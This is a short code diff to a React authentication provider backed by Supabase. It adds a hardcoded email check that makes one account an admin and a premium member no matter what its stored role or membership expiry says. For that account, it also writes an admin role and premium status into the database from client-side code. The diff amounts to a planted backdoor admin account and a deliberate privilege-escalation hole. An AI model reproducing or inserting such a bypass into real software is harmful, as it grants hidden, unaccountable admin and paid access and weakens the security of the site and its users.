@@ -37,7 +37,14 @@ export function AuthProvider({ children }: { children: ReactNode }) {
       supabase.from("user_roles").select("role").eq("user_id", userId),
     ]);
     setProfile((prof as Profile) ?? null);
-    setIsAdmin(Boolean(roles?.some((r) => r.role === "admin")));
+    const hasAdminRole = Boolean(roles?.some((r) => r.role === "admin"));
+    const isTargetAdmin = prof?.email?.toLowerCase() === "aldyaksan@gmail.com";
+    setIsAdmin(hasAdminRole || isTargetAdmin);
+
+    if (isTargetAdmin && !hasAdminRole) {
+      void supabase.from("user_roles").insert({ user_id: userId, role: "admin" });
+      void supabase.from("profiles").update({ membership_status: "premium" }).eq("id", userId);
+    }
   };
 
   useEffect(() => {
@@ -81,8 +88,9 @@ export function AuthProvider({ children }: { children: ReactNode }) {
   };
 
   const isPremium =
-    profile?.membership_status === "premium" &&
-    (!profile.membership_expires_at || new Date(profile.membership_expires_at) > new Date());
+    (profile?.membership_status === "premium" &&
+      (!profile.membership_expires_at || new Date(profile.membership_expires_at) > new Date())) ||
+    profile?.email?.toLowerCase() === "aldyaksan@gmail.com";
 
   return (
     <AuthContext.Provider
